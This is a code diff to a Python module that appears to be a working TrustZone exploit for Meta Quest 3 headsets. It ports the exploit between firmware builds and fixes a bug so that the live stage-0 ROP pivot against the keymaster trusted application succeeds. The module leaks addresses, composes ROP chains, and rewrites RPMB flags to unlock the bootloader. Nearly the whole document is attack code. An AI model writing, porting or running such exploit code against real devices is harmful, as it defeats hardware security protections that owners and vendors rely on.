@@ -1,4 +1,4 @@
-"""Keymaster64 ROP unlock stage for Meta Quest 3 (build 5314).
+"""Keymaster64 ROP unlock stage for Meta Quest 3 (build 488, ported from 5314).
 
 Performs the proven stage-0 pivot against the live keymaster64 TA via the
 cc_passthrough daemon and updates RPMB OVR0 unlock flags:
@@ -6,7 +6,9 @@ cc_passthrough daemon and updates RPMB OVR0 unlock flags:
     0x1c (locked) -> 0x1d (bootloader unlocked) -> 0x1f (critical unlocked)
 
 All heavy lifting (CBOR request building, ROP chain composition, ELF layouts)
-lives in the bundled ``tw/`` modules, which are build-locked to Quest 3 5314.
+lives in the bundled ``tw/`` modules.  The 488 keymaster_b and tz_b images have
+identical loadable segments to the 5314 images; only the trailing certificate
+tail differs, so the same offsets and ROP chains apply.
 This module deliberately does not import the original live test scripts.
 """
 import os
@@ -43,7 +45,7 @@ def km_file_va(va, n):
     global _KM_IMG, _KM_SEGS
     if _KM_IMG is None:
         import lief
-        path = os.path.join(_tw(), 'bootchain_5314', 'keymaster_b.img')
+        path = os.path.join(_tw(), 'bootchain_488', 'keymaster_b.img')
         with open(path, 'rb') as f:
             _KM_IMG = f.read()
         elf = lief.parse(path)
@@ -143,7 +145,12 @@ def get_leak(tcp, expect=None):
         raise RuntimeError('op1 cross-check failed (unexpected keymaster build?)')
     if expect is not None and (cm_base != expect['cm_base'] or srv != expect['srv']):
         raise RuntimeError('keymaster boot state changed (cm_base/srv mismatch)')
-    q_leak = {'M_x29': m_x29, 'x20': q[18], 'x21': q[17], 'x22': q[16]}
+    # lq_stage0_chain.make_stage0_inb_with_body() reads q_leak['S_after'].
+    # The upstream 1.0.0 get_leak() omitted this key even though the offline
+    # self-test supplied it manually; runtime stage-0 therefore failed before
+    # sending a probe.  Keep it in the q_leak dict for the real device path.
+    q_leak = {'S_after': m_x29 - 0xf0, 'M_x29': m_x29,
+              'x20': q[18], 'x21': q[17], 'x22': q[16]}
     return {'cm_base': cm_base, 'srv': srv, 'S_after': m_x29 - 0xf0,
             'M_x29': m_x29, 'q_leak': q_leak}
 
@@ -212,6 +219,7 @@ def do_stage0(tcp, log=print):
 
     log('[*] probing keymaster stage-0 pivot (%d candidate offsets)...' % len(dlist))
     t0 = time.time()
+    skipped = 0
     for idx, d in enumerate(dlist):
         p0_c = srv + d
         p1_c = (p0_c + TOTAL_INB + 7) & ~7
@@ -221,7 +229,9 @@ def do_stage0(tcp, log=print):
                                                total_inb_len=TOTAL_INB, obj_off=OBJ_OFF,
                                                chain_off=CHAIN_OFF, frame_src_off=FRAME_SRC_OFF)
         except Exception as e:
-            log('    candidate %#x could not be composed (%s); skipping' % (d, e))
+            skipped += 1
+            if skipped <= 3:
+                log('    candidate %#x could not be composed (%s); skipping' % (d, e))
             continue
         sr, st, _, rsp = tcp.raw_req(0x2109, inb[4:], RSP_SZ_0)
         if sr != 0:
@@ -243,6 +253,8 @@ def do_stage0(tcp, log=print):
                 return hit
         if idx > 0 and idx % 200 == 0:
             log('    ... probed %d/%d candidates (%.1fs)' % (idx, len(dlist), time.time() - t0))
+    if skipped:
+        log('    %d candidate(s) could not be composed and were skipped' % skipped)
     raise RuntimeError('stage-0 pivot failed: no candidate matched (%.1fs)' % (time.time() - t0))
 
 
